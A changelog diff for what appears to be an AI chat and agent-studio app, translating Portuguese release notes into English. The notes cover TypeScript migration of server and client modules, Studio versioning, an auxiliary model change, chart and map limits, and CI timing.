+  if `outline-none` without focus, arbitrary z-index, more than 6 font sizes or loose style values
+  above the budget come back. `docs/ui-tokens.md` documents the type scale, the z-index scale, the focus
+  ring rule and the touch target rule.
+- **Server leaf modules now in strict TypeScript.** `server/usage`, `serving`, `authz`,
+  `requestIdentity`, `runIdentity`, `resourceTags`, `fifoLimiter` and `toolRouting` go from `.js`
+  to `.ts` with no behavior change: the same exports, signatures and returns, now
+  with types that `npm run typecheck` verifies. Type errors show up in CI instead of in production.
+- **The test runner discovers `*.test.ts` and `*.test.mts`.** `node tests/run.mjs` and the CI tests job
+  run those files natively (Node ≥ 22.18), and `tests/runner.test.mjs` fails if any versioned
+  `*.test.*` is left out of the list, so that no test silently stops running. The
+  tests of the converted modules became `.test.ts`, and `authz` gained its first test.
+- **The CI typecheck job no longer has a fallback.** It always runs `npm run typecheck`
+  (before, it passed with a warning if the script did not exist).
+- **`CONTRIBUTING.md` (EN, pt-BR, es) documents the TypeScript conversion recipe**, the same
+  one for the next batches.
+- **More server leaf modules in strict TypeScript.** `server/toolMetadata`, `toolRecap`,
+  `mcpCredentials`, `files`, `transcribe`, `imageStore` and `warehouse` go from `.js` to `.ts`
+  with no behavior change: the same exports, signatures and returns, now with types
+  that `npm run typecheck` verifies. Type errors in these modules show up in CI instead of in
+  production. The `toolMetadata`, `toolRecap` and `mcpCredentials` tests became `.test.ts`, with the
+  same assertions.
+- **More leaf server modules in strict TypeScript.** `server/vectorSearch`, `genie`, `skills`,
+  `compaction`, `web`, `a2aGuard`, `externalMcp`, and `mcpClient` move from `.js` to `.ts` with no
+  behavior change: the same exports, signatures, and returns, now with types that
+  `npm run typecheck` verifies. The corresponding tests became `.test.ts` (the same assertions) and
+  the importers point to the `.ts` path. Type errors show up in CI instead of in production.
+- **More server modules in strict TypeScript.** `server/access`, `audit`, `memory`, `retention`,
   `artifactTools`, `artifactPersist`, `ownerScopedWrites`, `turnLock`, `telemetry`, `costs`, `models`,
-  `orgInstructions`, `identityBinding`, `log`, `sse`, `csrfGuard` e `securityHeaders` passam de `.js`
-  para `.ts` sem nenhuma mudança de comportamento: os mesmos exports, assinaturas e retornos, agora com
-  tipos que o `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas
-  asserções) e os importadores apontam para o caminho `.ts`. O teste que proíbe `console.*` em `server/`
-  passou a olhar também os arquivos `.ts`. Erros de tipo aparecem no CI em vez de em produção.
-- **Busca na web e middlewares do servidor em TypeScript estrito.** Todos os módulos de
-  `server/webSearch/` (cadeia de provedores MCP-first, adaptadores Brave/Tavily/SearXNG, disponibilidade
-  por usuário, erros) e de `server/middleware/` (`auth`, `requireAdmin`, `ensureReady`, `rateLimit`,
-  `requestId`, `security`, `index`) passam de `.js` para `.ts` sem nenhuma mudança de comportamento: os
-  mesmos exports, assinaturas, retornos e a mesma ordem dos middlewares, agora com tipos que o
-  `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas asserções) e os
-  importadores apontam para o caminho `.ts`. Erros de tipo aparecem no CI em vez de em produção.
-- **Núcleo do servidor em TypeScript estrito, grupo a (motor de turno, tools e LLM).** Os módulos
-  `server/turn`, `tools`, `llm`, `mcpWarm`, `analysis`, `blocks` e `version` passam de `.js` para `.ts`
-  sem nenhuma mudança de comportamento: os mesmos exports, assinaturas e retornos, agora com tipos que
-  o `npm run typecheck` verifica. Os testes correspondentes viraram `.test.ts` (as mesmas asserções) e
-  os importadores apontam para o caminho `.ts`. Erros de tipo aparecem no CI em vez de em produção.
-- **Camada de banco do servidor em TypeScript estrito.** `server/db.ts` e os módulos de `server/db/`
-  (`admin`, `adminUsage`, `backfillUsage`, `ephemeral`, `grants`, `memory`, `migrate`, `pool`,
-  `projects`, `rls`, `turnCommit`) passam de `.js` para `.ts` sem nenhuma mudança de comportamento: os
-  mesmos exports, assinaturas e retornos, agora com tipos que o `npm run typecheck` verifica. Os testes
-  `migrate`, `pgSsl`, `searchVectorAnn`, `schemaAiPrism` e `turnCommit` viraram `.test.ts` (as mesmas
-  asserções), os importadores e as referências nos documentos apontam para o caminho `.ts`, e o teste de
-  lint que garante `withClient(` só em `server/db/pool.ts` passou a varrer também arquivos `.ts`.
-  Erros de tipo aparecem no CI em vez de em produção. Corrige também um comentário que ainda dizia que
-  o caminho ANN da busca vetorial dá "a resposta exata": ela é exata só quando a completude é provada,
-  senão volta para a consulta exata.
-- **As rotas HTTP do servidor em TypeScript estrito.** Todos os módulos de `server/routes/` (admin, custos,
-  decks, templates de deck, documentos, imagens, MCP, memória, mensagens, modelos, projetos, sessões,
-  skills, planilhas, busca de ferramentas, busca na web, saúde e arquivos estáticos) passam de `.js` para
-  `.ts` sem nenhuma mudança de comportamento: as mesmas rotas, a mesma cadeia de middlewares, os mesmos
-  exports, assinaturas e retornos, agora com tipos que o `npm run typecheck` verifica. Os testes das rotas
-  viraram `.test.ts` (as mesmas asserções). Cada `.js` em `server/routes/` ficou como um re-export de uma
-  linha, porque o `server/index.js` (ainda em JavaScript) os importa por esse caminho.
-- **Módulos de deck e exportação do servidor agora em TypeScript estrito.** `deckHtmlGenerate`,
+  `orgInstructions`, `identityBinding`, `log`, `sse`, `csrfGuard` and `securityHeaders` move from `.js`
+  to `.ts` with no behavior change: the same exports, signatures and returns, now with
+  types that `npm run typecheck` checks. The corresponding tests became `.test.ts` (the same
+  assertions) and importers point to the `.ts` path. The test that forbids `console.*` in `server/`
+  now also looks at `.ts` files. Type errors show up in CI instead of in production.
+- **Web search and server middlewares in strict TypeScript.** All modules in
+  `server/webSearch/` (MCP-first provider chain, Brave/Tavily/SearXNG adapters, per-user
+  availability, errors) and `server/middleware/` (`auth`, `requireAdmin`, `ensureReady`, `rateLimit`,
+  `requestId`, `security`, `index`) move from `.js` to `.ts` with no behavior change: the
+  same exports, signatures, returns and the same middleware order, now with types that
+  `npm run typecheck` verifies. The corresponding tests became `.test.ts` (the same assertions) and the
+  importers point to the `.ts` path. Type errors show up in CI instead of in production.
+- **Server core in strict TypeScript, group a (turn engine, tools and LLM).** The modules
+  `server/turn`, `tools`, `llm`, `mcpWarm`, `analysis`, `blocks` and `version` move from `.js` to `.ts`
+  with no behavior change: the same exports, signatures and returns, now with types that
+  `npm run typecheck` verifies. The corresponding tests became `.test.ts` (the same assertions) and
+  the importers point to the `.ts` path. Type errors show up in CI instead of in production.
+- **Server database layer in strict TypeScript.** `server/db.ts` and the `server/db/` modules (`admin`, `adminUsage`,
+  `backfillUsage`, `ephemeral`, `grants`, `memory`, `migrate`, `pool`, `projects`, `rls`, `turnCommit`) move from `.js` to
+  `.ts` with no behavior change: the same exports, signatures and returns, now with types that `npm run typecheck`
+  verifies. The `migrate`, `pgSsl`, `searchVectorAnn`, `schemaAiPrism` and `turnCommit` tests became `.test.ts` (the same
+  assertions), importers and references in the docs point to the `.ts` path, and the lint test that ensures `withClient(`
+  only in `server/db/pool.ts` now also scans `.ts` files. Type errors show up in CI instead of in production. It also
+  fixes a comment that still said the ANN path of vector search gives "a resposta exata": it is exact only when
+  completeness is proven, otherwise it falls back to the exact query.
+- **The server's HTTP routes in strict TypeScript.** All modules in `server/routes/` (admin, costs,
+  decks, deck templates, documents, images, MCP, memory, messages, models, projects, sessions,
+  skills, spreadsheets, tool search, web search, health and static files) move from `.js` to
+  `.ts` with no behavior change: the same routes, the same middleware chain, the same
+  exports, signatures and returns, now with types that `npm run typecheck` checks. The route tests
+  became `.test.ts` (the same assertions). Each `.js` in `server/routes/` stayed as a one-line
+  re-export, because `server/index.js` (still JavaScript) imports them by that path.
+- **Server deck and export modules now in strict TypeScript.** `deckHtmlGenerate`,
   `deckHtmlPolicy`, `deckHtmlStream`, `decks`, `pptxIngest`, `docx-export`, `xlsx-export`,
-  `templatePayload`, `sanitizeDsHtml`, `projectContext` e `server/lib/*` (`artifactReadOnly`,
-  `deckRevision`, `embeddings`, `tweak`) passam de `.js` para `.ts` sem nenhuma mudança de
-  comportamento: os mesmos exports, assinaturas e retornos, agora com tipos que o
-  `npm run typecheck` verifica. Os testes desses módulos viraram `.test.ts`, com as mesmas
-  asserções, e as referências de caminho nos documentos foram atualizadas.
-- **Camada base do cliente (`lib/**`, `hooks/**`, `api`, `a11yBudget`, `chartExport`, `pdfExport`)
-  agora em TypeScript estrito.** Os módulos que todo componente importa passam de `.js` para
-  `.ts` sem nenhuma mudança de comportamento na interface: os mesmos exports, assinaturas e
-  retornos, agora com tipos que o `npm run typecheck` verifica. Os catálogos de idioma `pt` e `es`
-  são tipados contra o catálogo `en`, então uma chave faltando ou sobrando vira erro de tipo antes
-  do teste de paridade. Os testes desses módulos viraram `.test.ts`, com as mesmas asserções, e o
-  teste de orçamento de acessibilidade passa a varrer também componentes `.tsx`. A receita de
-  conversão do cliente (props, eventos, testes) entrou no `CONTRIBUTING.md`, em português,
-  inglês e espanhol, para os próximos grupos de componentes.
-- **Tipos do React 18 e do Vite no projeto.** `@types/react` e `@types/react-dom` entram como
-  devDependencies (nada vai para o bundle) e o `tsconfig.json` passa a incluir `vite/client`.
-- **Casca do app (`App`, `main`, `app/**` e `lib/i18n`) agora em TypeScript estrito.** O ponto de
-  entrada, a casca de layout, a visão do chat, o cabeçalho, os avisos (toasts), as telas de erro e
-  os hooks de sessões, configurações, estúdios, foco do deck e turnos passam de `.js`/`.jsx` para
-  `.ts`/`.tsx` sem nenhuma mudança de comportamento na interface: os mesmos exports, props e
-  retornos, sem alteração de marcação, classes ou atributos de acessibilidade. Os tipos agora
-  descrevem a conversa, as mensagens do turno, as rotas e o catálogo de modelos, e o
-  `npm run typecheck` os verifica. Os testes desses módulos viraram `.test.ts`, com as mesmas
-  asserções.
-- **Componentes da raiz do cliente (`client/src/components/*`) agora em TypeScript estrito.** Os 37
-  componentes e módulos da pasta (Sidebar, Composer, Message, as telas de configurações, os três
-  estúdios de apresentação, planilha e documento, os seletores de modelo e ferramentas, entre outros)
-  passam de `.jsx` para `.tsx` sem nenhuma mudança de comportamento: os mesmos exports, props,
-  marcação, classes e atributos de acessibilidade, agora com tipos que o `npm run typecheck`
-  verifica. O teste de pureza de tokens das configurações (`settingsTokens.test.ts`) continua lendo
-  os fontes, agora `.tsx`.
-- **Blocos, mensagem, compositor e boas-vindas do cliente agora em TypeScript estrito.** Os 28
-  módulos de `components/blocks`, `message`, `composer` e `welcome` passam de `.js`/`.jsx` para
-  `.ts`/`.tsx` sem nenhuma mudança de comportamento: mesmos exports, props, marcação, classes e
-  atributos de acessibilidade, agora com tipos que o `npm run typecheck` verifica. Os testes
-  desses módulos viraram `.test.ts`, com as mesmas asserções.
-- **O Tailwind e a auditoria de tokens passam a varrer também `.ts`/`.tsx`.** Sem isso, as classes
-  usadas só em componentes `.tsx` seriam removidas do CSS final.
-- **Projetos, deck, estúdios e custos no cliente agora em TypeScript estrito.** Os 30 módulos de
-  `components/projects`, `components/deck`, `components/studio` e `components/costs` passam de
-  `.js`/`.jsx` para `.ts`/`.tsx` sem nenhuma mudança de comportamento na interface: os mesmos
-  exports, props e retornos, sem alteração de marcação, classes, `aria` ou estilos, e os iframes
-  do editor de slides mantêm o `sandbox` e a checagem de origem das mensagens como estavam. Os
-  formatos de projeto, membro, arquivo e chat, e a fila de salvamento dos estúdios, agora têm tipos
-  verificados pelo `npm run typecheck`. Os 9 testes desses módulos viraram `.test.ts`, com as mesmas
-  asserções, e o teste estático dos estúdios passa a procurar as importações `.tsx`. As
-  referências a esses arquivos em `SECURITY.md`, no modelo de ameaças e no ADR 0015 foram
-  atualizadas (EN, pt-BR e es).
-- A aba de Configurações passa de, no máximo, 7 para 8 itens para administradores quando agentes estão ligados
-  (`MAX_VISIBLE_TABS`); com agentes desligados, continuam 7.
-- **Agentes agendados e MCP Apps: runbook de operação com o que foi medido ao vivo.** `docs/operations.md` ganha a seção 6.15
-  (ativar com `AGENTS_ENABLED` e o interruptor do administrador, permissões do service principal, consultas de
-  monitoramento, desativar e reverter) e a 6.16 (MCP Apps). A linha da 6.14 que dizia que nada inicia o núcleo da execução
-  foi corrigida. O modelo de ameaças ganha a seção 3.2 (execuções sem supervisão) e a governança de frotas ganha a linha de
-  custo dos agentes agendados. A 6.16 registra que o Unity AI Gateway repassa `extensions`, o `_meta` das tools e o
-  `resources/read`, que o proxy do Apps não altera os cabeçalhos da View, e que um servidor MCP hospedado no Databricks Apps
-  exige `CAN_USE` para o service principal da conexão. O que não foi observado (suspensão do Lakebase, o slot seguinte a um
-  revoke, a captura de uma View em um turno de chat real) está marcado como não verificado. Sem mudança de código.
+  `templatePayload`, `sanitizeDsHtml`, `projectContext` and `server/lib/*` (`artifactReadOnly`,
+  `deckRevision`, `embeddings`, `tweak`) go from `.js` to `.ts` with no
+  behavior change: the same exports, signatures and returns, now with types that
+  `npm run typecheck` checks. The tests of these modules became `.test.ts`, with the same
+  assertions, and the path references in the documents were updated.
+- **Client base layer (`lib/**`, `hooks/**`, `api`, `a11yBudget`, `chartExport`, `pdfExport`)
+  now in strict TypeScript.** The modules every component imports move from `.js` to
+  `.ts` with no behavior change in the interface: the same exports, signatures, and
+  returns, now with types that `npm run typecheck` verifies. The `pt` and `es` language catalogs
+  are typed against the `en` catalog, so a missing or extra key becomes a type error before the
+  parity test. The tests for these modules became `.test.ts`, with the same assertions, and the
+  accessibility budget test now also scans `.tsx` components. The client conversion recipe
+  (props, events, tests) was added to `CONTRIBUTING.md`, in Portuguese,
+  English, and Spanish, for the next groups of components.
+- **React 18 and Vite types in the project.** `@types/react` and `@types/react-dom` are added as
+  devDependencies (nothing goes into the bundle) and `tsconfig.json` now includes `vite/client`.
+- **App shell (`App`, `main`, `app/**` and `lib/i18n`) now in strict TypeScript.** The entry
+  point, the layout shell, the chat view, the header, the notices (toasts), the error screens and
+  the hooks for sessions, settings, studios, deck focus and turns move from `.js`/`.jsx` to
+  `.ts`/`.tsx` with no behavior change in the interface: the same exports, props and
+  returns, with no change to markup, classes or accessibility attributes. The types now
+  describe the conversation, the turn messages, the routes and the model catalog, and
+  `npm run typecheck` checks them. The tests of those modules became `.test.ts`, with the same
+  assertions.
+- **Client root components (`client/src/components/*`) now in strict TypeScript.** The 37
+  components and modules in the folder (Sidebar, Composer, Message, the settings screens, the three
+  presentation, spreadsheet and document studios, the model and tool pickers, among others)
+  go from `.jsx` to `.tsx` with no behavior change: the same exports, props,
+  markup, classes and accessibility attributes, now with types that `npm run typecheck`
+  checks. The settings token purity test (`settingsTokens.test.ts`) still reads
+  the sources, now `.tsx`.
+- **Client blocks, message, composer, and welcome now in strict TypeScript.** The 28
+  modules in `components/blocks`, `message`, `composer`, and `welcome` move from `.js`/`.jsx` to
+  `.ts`/`.tsx` with no behavior change: same exports, props, markup, classes, and
+  accessibility attributes, now with types that `npm run typecheck` verifies. The tests
+  for these modules became `.test.ts`, with the same assertions.
+- **Tailwind and the token audit now also scan `.ts`/`.tsx`.** Without this, classes
+  used only in `.tsx` components would be removed from the final CSS.
+- **Projects, deck, studios and costs on the client now in strict TypeScript.** The 30 modules of
+  `components/projects`, `components/deck`, `components/studio` and `components/costs` go from
+  `.js`/`.jsx` to `.ts`/`.tsx` with no behavior change in the interface: the same
+  exports, props and returns, with no change to markup, classes, `aria` or styles, and the slide editor's
+  iframes keep the `sandbox` and the message origin check as they were. The
+  project, member, file and chat shapes, and the studios' save queue, now have types
+  checked by `npm run typecheck`. The 9 tests of these modules became `.test.ts`, with the same
+  assertions, and the studios' static test now looks for the `.tsx` imports. The
+  references to these files in `SECURITY.md`, in the threat model and in ADR 0015 were
+  updated (EN, pt-BR and es).
+- The Settings tab goes from at most 7 to 8 items for administrators when agents are on
+  (`MAX_VISIBLE_TABS`); with agents off, it stays at 7.
+- **Scheduled agents and MCP Apps: operations runbook with what was measured live.** `docs/operations.md` gains section 6.15
+  (enabling with `AGENTS_ENABLED` and the administrator switch, service principal permissions, monitoring
+  queries, disabling and rolling back) and 6.16 (MCP Apps). The line in 6.14 that said nothing starts the execution core
+  was corrected. The threat model gains section 3.2 (unsupervised runs) and fleet governance gains the
+  cost line for scheduled agents. 6.16 records that the Unity AI Gateway passes through `extensions`, the tools' `_meta` and
+  `resources/read`, that the Apps proxy does not alter the View's headers, and that an MCP server hosted on Databricks Apps
+  requires `CAN_USE` for the connection's service principal. What was not observed (Lakebase suspension, the slot following a
+  revoke, capturing a View in a real chat turn) is marked as unverified. No code change.
 - The model and tool loop of a chat turn moved from `server/turn.ts` into `server/modelToolLoop.ts`, with no change in behaviour for chat, continue and regenerate.
-- Os logs de `server/routes/studioAgents.ts` registram só o código (ou a classe) do erro e os ids
-  do agente, da execução e do pedido, nunca o texto da exceção.
-- O item "Agentes" da barra lateral agora fica sempre visível e abre a nova aba. Os agentes agendados (W4-4)
-  passam para `#/schedules`, com o item "Agentes agendados", que continua só aparecendo quando o recurso está
-  ligado; a página em si não mudou.
-- **Salvar no Studio cria uma versão.** `PUT /api/studio-agents/:id/graph` passa a gravar o próximo registro imutável
-  (v1, v2, …) por compare-and-set em `baseVersion` (a última versão que o cliente tem; `0` quando não há nenhuma).
-  Salvar o mesmo conteúdo da última versão não cria outra. `POST …/publish` agora fixa uma versão que já existe
-  (`{ version }`, 404 se não existir) e não cria versão. `GET /api/studio-agents/:id` devolve `latestVersion`. Quem é
-  dono ou editor pode executar qualquer versão salva, inclusive a última, sem publicá-la; a aba Executar diz qual versão
-  roda e, com mudanças não salvas, salva antes como a próxima versão.
-- No Studio, ao confirmar um conflito (409), "Recarregar e reaplicar" mescla campo a campo: a sua edição de um campo não
-  desfaz a edição de outra pessoa em outro campo do mesmo nó, e os campos que os dois mudaram ficam com o seu valor e
-  são listados.
-- Sair do Studio com mudanças não salvas (barra lateral, "Voltar", voltar do navegador) pergunta antes.
-- Ferramentas do nó "Agente com ferramentas": espaços Genie, índices de Vector Search, conexões MCP e funções do
-  Unity Catalog agora têm seletores com a lista da própria pessoa; o Studio só oferece os grupos que o nó consegue
-  executar (Genie One, Genie, Vector Search, Unity Catalog e MCP externo).
-- Os textos do Studio são carregados junto com o bloco do Studio, não no bundle principal.
-- A aba Agentes de Configurações agora aparece sempre para administradores (é onde fica a fila); o painel de agentes agendados dentro dela continua só com o recurso ligado.
-- **Título da sessão, classificador de intenção e rótulos de assets do DS agora usam o Claude Haiku 5.5.**
-  O Haiku 4.5 está sendo aposentado, então as chamadas auxiliares migraram para o 5.5 (uma única constante,
-  `AUX_FAST_MODEL`). Como o 5.5 rejeita `temperature`, essas chamadas não a enviam mais, e pedem o menor
-  esforço de raciocínio (`low`) para que o raciocínio oculto não consuma o orçamento minúsculo de tokens.
-  O timeout do classificador de intenção continua em 4s (ele é aguardado antes do primeiro token, e a meta
-  de primeiro token é p95 <= 4s); ao estourar, vale o resultado do regex, e o título continua caindo no
-  trecho da mensagem. A extração de memória usa o mesmo modelo auxiliar e também passa ao 5.5. O Haiku 4.5 segue no catálogo, desativado por padrão, para quem já o
-  escolheu. Só uma chamada real de título foi feita (2,14s); a distribuição de latência não foi medida. READMEs (en, pt-BR, es) atualizados.
-- **O gate do classificador de intenção entende espanhol e o orçamento do Haiku subiu de 60 para 150 tokens.**
-  Pedidos em espanhol (presentación, diapositivas, hoja de cálculo, informe, carta, imagen, logotipo, com e
-  sem acento) agora chegam ao classificador, e uma resposta sem texto por raciocínio oculto
-  (`finish_reason: length`) deixou de ser comum. O orçamento do título não mudou.
+- The logs of `server/routes/studioAgents.ts` record only the error's code (or class) and the ids
+  of the agent, the run and the request, never the exception text.
+- The sidebar's "Agentes" item is now always visible and opens the new tab. Scheduled agents (W4-4)
+  move to `#/schedules`, with the "Agentes agendados" item, which still only appears when the feature
+  is on; the page itself did not change.
+- **Saving in the Studio creates a version.** `PUT /api/studio-agents/:id/graph` now writes the next immutable record
+  (v1, v2, …) by compare-and-set on `baseVersion` (the latest version the client has; `0` when there is none).
+  Saving the same content as the latest version does not create another. `POST …/publish` now pins a version that already exists
+  (`{ version }`, 404 if it does not exist) and does not create a version. `GET /api/studio-agents/:id` returns `latestVersion`. Owners
+  and editors can run any saved version, including the latest, without publishing it; the Run tab says which version
+  runs and, with unsaved changes, first saves them as the next version.
+- In the Studio, when confirming a conflict (409), "Recarregar e reaplicar" merges field by field: your edit to one field does not
+  undo another person's edit to a different field of the same node, and fields both of you changed keep your value and
+  are listed.
+- Leaving the Studio with unsaved changes (sidebar, "Voltar", browser back) asks first.
+- Tools of the "Agente com ferramentas" node: Genie spaces, Vector Search indexes, MCP connections and Unity Catalog
+  functions now have selectors with the person's own list; the Studio only offers the groups the node can
+  run (Genie One, Genie, Vector Search, Unity Catalog and external MCP).
+- The Studio's texts are loaded together with the Studio chunk, not in the main bundle.
+- The Agents tab in Settings now always appears for administrators (it is where the queue lives); the scheduled agents panel inside it still shows only with the feature on.
+- **Session title, intent classifier and DS asset labels now use Claude Haiku 5.5.**
+  Haiku 4.5 is being retired, so the auxiliary calls migrated to 5.5 (a single constant,
+  `AUX_FAST_MODEL`). Since 5.5 rejects `temperature`, these calls no longer send it, and they ask for the lowest
+  reasoning effort (`low`) so hidden reasoning does not consume the tiny token budget.
+  The intent classifier timeout stays at 4s (it is awaited before the first token, and the first-token
+  target is p95 <= 4s); on overrun, the regex result applies, and the title still falls back to the
+  message excerpt. Memory extraction uses the same auxiliary model and also moves to 5.5. Haiku 4.5 stays in the catalog, disabled by default, for those who already
+  chose it. Only one real title call was made (2.14s); the latency distribution was not measured. READMEs (en, pt-BR, es) updated.
+- **The intent classifier gate understands Spanish and the Haiku budget went from 60 to 150 tokens.**
+  Spanish requests (presentación, diapositivas, hoja de cálculo, informe, carta, imagen, logotipo, with and
+  without accents) now reach the classifier, and a reply with no text because of hidden reasoning
+  (`finish_reason: length`) is no longer common. The title budget did not change.
 
-- **Falhas do OpenJev e respostas truncadas do Haiku.** Um erro HTTP, timeout, erro de rede ou resposta
-  ilegível do OpenJev agora gera um aviso de log por tipo (a cada 10 minutos, sem o texto da mensagem), e o
-  Haiku segue decidindo. Uma resposta do Haiku cortada pelo limite de tokens (`finish_reason: length`) vale
-  como "sem resposta" (decidem os regex), mesmo que o JSON truncado pareça válido. Os substantivos de dados em
-  espanhol (datos, ventas, ingresos…) só contam junto de um possessivo ou verbo de consulta e nunca abrem o
-  gate sozinhos.
-- **Títulos de conversa sem emoji, mais profissionais** (`server/llm.ts`, `server/turn.ts`). O modelo auxiliar (Haiku 5.5)
-  agora recebe a instrução de gerar um título conciso e específico de 3 a 6 palavras, no idioma da conversa, em
-  sentence case, sem emoji, aspas ou ponto final. A saída passa por um sanitizador no servidor (`sanitizeTitle`) que
-  remove emoji/pictogramas (incluindo keycaps), aspas (latinas e CJK), pontuação final e espaços extras, e usa o início do prompt quando nada sobra ou o resultado não tem nenhuma letra. O
-  título provisório e o de fallback também deixam de ter emoji ("Nova conversa"). Títulos já gravados não são migrados.
-- **Mapa coroplético aceita todos os municípios.** O limite de linhas de um coroplético passou de 250 para 5.570 (o número de
-  municípios do IBGE, a maior camada que existe): um mapa dos 645 municípios de São Paulo agora traz os 645 valores. O mapa de
-  pontos mantém o seu limite de 500. Linhas além do limite não somem em silêncio: o chat e a figura do slide mostram quantas
-  ficaram sem desenhar. Um mapa dos 5.570 municípios do Brasil (cerca de 137 KB) cabe no slide e vai para o .pptx: o limite de tamanho da especificação
-  do coroplético passou de 48 KB para 144 KB (os demais tipos mantêm 48 KB) e um slide com mapa pode passar dos 60.000 caracteres,
-  com uma folga de 1,5 milhão de caracteres no total do deck. Um corte nunca cai no meio de uma figura. Um mapa que não cabe mais na folga do deck não some: vira a tabela
-  com as primeiras linhas e uma nota (pt/en/es) dizendo quantas linhas ficaram de fora.
-- **Gráficos em chunks sob demanda**: o núcleo do ECharts (232,5 KB gzip) carrega com o primeiro gráfico; heatmap, treemap, sankey, boxplot, funil e haltere carregam só quando aparecem, atrás do esqueleto. Se um chunk falhar, o bloco mostra a tabela, uma nota e **Tentar de novo**. O Recharts saiu do bundle inicial (de 690,0 para 579,7 KB gzip).
-- **O bloco de gráfico oferece só Gráfico e Tabela**: as alternativas de tipo (barras/linhas/área/pizza) saíram, porque um formato escrito para um tipo não vale para outro; mudar o tipo é um pedido ao modelo. Uma matriz (mapa de calor ou pivô) lê a tabela como tabela dinâmica.
-- Um gráfico que não pode ser desenhado (spec inválido, tipo de mapa antes do renderizador de mapas, série malformada) mostra os dados em tabela com uma nota discreta, em vez de quebrar o bloco.
-- **Candidatos de gráfico são conjuntos de dados neutros.** Não carregam mais `chartType`: o gêmeo em pizza sumiu e
-  pivot e mapa de calor viraram uma só matriz. Cada candidato traz descritores (forma, linhas, tipo dos rótulos,
-  sinais dos valores) e `describeCandidates` imprime só eles (nenhum rótulo, valor ou nome de grupo; o modelo já tem os dados da tool). Uma referência sem `type` não ganha tipo do servidor: vira tabela e `chart_spec` registra `unknown_type`; o `format` que chega ao renderizador é exatamente o do modelo. Os números não mudaram; o
-  arquivo de referência (`scripts/fixtures/analysis-candidates.golden.json`) foi regenerado (23 → 15 candidatos).
-- **Duplicatas:** o mesmo dado no mesmo tipo é descartado; o mesmo dado em outro tipo é mantido (e contado).
-- **Mapas pelo caminho do servidor:** um candidato com descritor geográfico alimenta `choropleth`/`pointmap` por
-  referência, conferido contra o índice de chaves.
-- **Séries de tempo guardam até 120 pontos** (`line`, `area`, `combo`; os demais tipos de série seguem em 30), de modo
-  que o zoom automático acima de 60 pontos finalmente pode disparar e uma série diária não é cortada após um mês.
-- **Gráfico de planilha com tipo desconhecido não vira mais barra.** O servidor nunca troca o tipo escolhido pelo modelo: um tipo
-  que não existe (ou ausente) exporta a tabela com uma nota, sem gráfico, e registra `unknown_type`. Os tipos v1 saem como antes.
-- **Barras e áreas 100% empilhadas mostram o eixo de 0% a 100%** (antes 0 a 1), a menos que o formato do modelo diga outra coisa.
-- **Textos do modelo no `.xlsx` perdem os caracteres que o XML 1.0 não permite** (controles C0, substitutos soltos, U+FFFE e U+FFFF):
-  um tipo de gráfico desconhecido com esses caracteres deixava a planilha impossível de reabrir. A limpeza é única e vale para todo texto
-  da planilha (títulos, notas, rótulos, células, nomes de série, formato do gráfico).
-- **Sankey de planilha: lista de fluxos ou matriz é decidido pela tabela.** Qualquer texto na primeira coluna de valor faz dela uma lista de fluxos
-  (origem, destino, valor); as linhas sem destino ou sem valor ficam fora do gráfico e uma nota diz quantas. Sem texto nenhum, é uma matriz, como antes.
-- **CI: job de E2E com mais folga de tempo**: o limite do job `e2e` (`.github/workflows/ci.yml`) passou de 25 para 45 minutos, porque a suíte (cerca de 777 testes) já levava 23-24 minutos e cada onda de 2.0 adiciona specs. O passo "Upload report" agora tolera execuções canceladas ou com timeout (`continue-on-error`), então um timeout aparece como timeout e não como erro de artefato.
-- **Job de E2E termina na CI**: o Playwright roda com 4 workers (`E2E_WORKERS` sobrescreve; 1 volta ao modo serial) em vez de 1. A suíte completa cai de cerca de 25 min (o timeout do job) para cerca de 8 min, com os mesmos 675 testes e o mesmo baseline.
+- **OpenJev failures and truncated Haiku replies.** An HTTP error, timeout, network error or unreadable reply
+  from OpenJev now produces one log warning per type (every 10 minutes, without the message text), and
+  Haiku keeps deciding. A Haiku reply cut off by the token limit (`finish_reason: length`) counts
+  as "sem resposta" (the regexes decide), even if the truncated JSON looks valid. Spanish data nouns
+  (datos, ventas, ingresos…) only count alongside a possessive or a query verb and never open the
+  gate on their own.
+- **Chat titles without emoji, more professional** (`server/llm.ts`, `server/turn.ts`). The auxiliary model (Haiku 5.5)
+  now gets the instruction to generate a concise, specific title of 3 to 6 words, in the conversation's language, in
+  sentence case, with no emoji, quotes or trailing period. The output goes through a server-side sanitizer (`sanitizeTitle`) that
+  removes emoji/pictograms (including keycaps), quotes (Latin and CJK), trailing punctuation and extra spaces, and uses the start of the prompt when nothing is left or the result has no letters. The
+  provisional and fallback titles also no longer have emoji ("Nova conversa"). Titles already stored are not migrated.
+- **A choropleth accepts every municipality.** The row limit of a choropleth went from 250 to 5,570 (the number of IBGE
+  municipalities, the largest layer that exists): a map of the 645 municipalities of São Paulo now carries all 645
+  values. The point map keeps its limit of 500. Rows beyond the limit do not vanish silently: the chat and the slide
+  figure show how many were left undrawn. A map of the 5,570 municipalities of Brazil (about 137 KB) fits in the slide
+  and goes to the .pptx: the size limit of the choropleth spec went from 48 KB to 144 KB (the other types keep 48 KB)
+  and a slide with a map can exceed 60,000 characters, with an allowance of 1.5 million characters in the deck total. A
+  cut never lands in the middle of a figure. A map that no longer fits in the deck allowance does not vanish: it
+  becomes a table with the first rows and a note (pt/en/es) saying how many rows were left out.
+- **Charts in on-demand chunks**: the ECharts core (232.5 KB gzip) loads with the first chart; heatmap, treemap, sankey, boxplot, funnel and dumbbell load only when they appear, behind the skeleton. If a chunk fails, the block shows the table, a note and **Try again**. Recharts left the initial bundle (from 690.0 to 579.7 KB gzip).
+- **The chart block offers only Chart and Table**: the type alternatives (bars/lines/area/pie) are gone, because a format written for one type does not apply to another; changing the type is a request to the model. A matrix (heat map or pivot) reads the table as a pivot table.
+- A chart that cannot be drawn (invalid spec, map type before the map renderer, malformed series) shows the data in a table with a discreet note, instead of breaking the block.
+- **Chart candidates are neutral datasets.** They no longer carry `chartType`: the pie twin is gone and pivot and heat
+  map became a single matrix. Each candidate carries descriptors (shape, rows, label type, value signals) and
+  `describeCandidates` prints only those (no label, value or group name; the model already has the tool's data). A
+  reference without `type` does not get a type from the server: it becomes a table and `chart_spec` records
+  `unknown_type`; the `format` that reaches the renderer is exactly the model's. The numbers did not change; the
+  reference file (`scripts/fixtures/analysis-candidates.golden.json`) was regenerated (23 → 15 candidates).
+- **Duplicates:** the same data in the same type is dropped; the same data in another type is kept (and counted).
